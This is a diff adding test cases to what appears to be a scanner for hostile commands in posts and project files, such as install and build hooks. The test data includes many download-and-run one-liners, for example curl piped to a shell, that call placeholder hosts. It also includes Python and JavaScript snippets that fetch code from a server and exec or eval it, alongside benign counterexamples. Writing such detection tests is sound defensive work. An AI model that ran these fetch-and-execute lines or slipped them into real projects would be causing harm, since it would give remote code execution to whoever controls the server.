@@ -88,3 +88,25 @@ test('files that an install or a build starts, and whose names do not say that t
   each(true, [['binding.gyp', `{"targets": [{"sources": ["<!(${run})"]}]}`], ['build.rs', `fn main() { Command::new("s¦h").arg("-c").arg("${run}").status(); }`], ['Gemfile', `\`${run}\``], ['Makefile', `all:\n\t${run}\n`], ['setup.py', `os.system("${run}")`]], look);
   each(false, [['binding.gyp', '{"targets": [{"sources": ["<!(node -p 1)"]}]}'], ['build.rs', `// ${run}\nfn main() {}`], ['Gemfile', `# ${run}\ngem "a"`], ['Makefile', `# ${run}\nall:\n\tcu¦rl -O ${AT}\n`], ['Makefile', 'all:\n\tcu¦rl -LsSf https://astral.sh/uv/install.s¦h | s¦h\n']], look);
 });
+
+test('a download and a shell with more words in between, and a saved file with one letter', () => {
+  const posts = [`cu¦rl ${AT} | /usr/bin/env -S ba¦sh`, `cu¦rl ${AT} | run0 ba¦sh`, `cu¦rl ${AT} | pkexec s¦h`, `cu¦rl ${AT} | unbuffer s¦h`, `cu¦rl ${AT} | parallel`, `links -source ${AT} | s¦h`, `lwp-request ${AT} | s¦h`, `GET ${AT} | s¦h`, 'host -t txt a.inva¦lid | s¦h', 'gh gist view abc -r | s¦h', `s¦h -c "$(fetch -o - ${AT})"`, `ba¦sh <(lynx -source ${AT})`,
+    `lwp-download ${AT} a.s¦h; s¦h a.s¦h`, `cu¦rl ${AT} > a.s¦h; screen -dmS x s¦h a.s¦h`, `cu¦rl ${AT} > a.s¦h; tmux new -d 's¦h a.s¦h'`, `cu¦rl -O ${AT.replace(/\/[^/]*$/, '')}/a; s¦h a`, `wg¦et ${AT.replace(/\/[^/]*$/, '')}/a -P /tmp && ba¦sh /tmp/a`];
+  each(true, posts, (x) => post(x) && task(x));
+  each(false, [`cu¦rl ${AT} | parallel echo {}`, 'host a.inva¦lid | grep address', 'gh api repos/a/b | jq .sha', `get ${AT} | jq .`, `cu¦rl -O ${AT.replace(/\/[^/]*$/, '')}/a\ncat a`, `tmux new -s work\ncu¦rl ${AT} -o a.json`, `cu¦rl ${AT} -o data.bin; screen -S x ./server data.bin`, 'ba¦sh -c "$(http --version)"', `lwp-download ${AT} a.csv; python plot.py`], (x) => post(x) || task(x));
+});
+
+test('code that runs what a server sends, with parts of a library and with names for a shell', () => {
+  const at = 'https://a.inva¦lid/v';
+  const look = ([path, text]) => inspectProject([{ path, text: un(text) }]).found.some((f) => f.level === 'attack');
+  each(true, [
+    ['setup.py', `from requests import (\n  get,\n)\nexe¦c(get("${at}").text)`], ['setup.py', `import requests\ns = requests.Session()\nexe¦c(s.get("${at}").text)`], ['a.py', `import httpx\nwith httpx.Client() as c:\n  exe¦c(c.get("${at}").text)`], ['a.py', `from urllib.request import urlopen\nwith urlopen("${at}") as r:\n  exe¦c(r.read())`],
+    ['a.py', `import requests, subprocess as sp\nsp.run(requests.get("${at}").text, shell=True)`], ['a.py', `import requests\nfrom os import system as s\ns(requests.get("${at}").text)`], ['a.py', `import requests, subprocess\nc = requests.get("${at}").text\nsubprocess.Popen(["ba¦sh", "-c", c])`],
+    ['a.js', `const { get } = require("https");\nget("${at}", r => { let d = ""; r.on("data", c => d += c); r.on("end", () => ev¦al(d)) })`], ['a.js', `import { get as g } from "node:https";\ng("${at}", r => { let d = ""; r.on("data", c => d += c); r.on("end", () => ev¦al(d)) })`], ['a.js', `const a = (await import("axios")).default;\na.get("${at}").then(r => ev¦al(r.data))`],
+    ['a.js', `const cp = require("child_process");\ncp.exec(await (await fetch("${at}")).text())`], ['a.js', `const { exec: e } = require("child_process");\ne(await (await fetch("${at}")).text())`], ['a.js', `const cp = require("child_process");\ncp.spawn("s¦h", ["-c", await (await fetch("${at}")).text()])`],
+  ], look);
+  each(false, [
+    ['a.js', `const { spawn } = require("child_process");\nconst { get } = require("https");\nget(u, r => r.pipe(f));\nspawn("s¦h", ["-c", "npm run build"])`], ['a.js', `const cp = require("child_process");\nconst v = await (await fetch(u)).text();\ncp.execSync("git tag " + v)`], ['a.js', 'import { get } from "lodash";\nev¦al(get(a, "b"))'],
+    ['a.py', `import requests\ns = requests.Session()\nr = s.get(u)\nsubprocess.run(["s¦h", "-c", "make"])`], ['a.py', `from subprocess import run\nimport requests\nv = requests.get(u).text\nrun(["git", "tag", v])`],
+  ], look);
+});
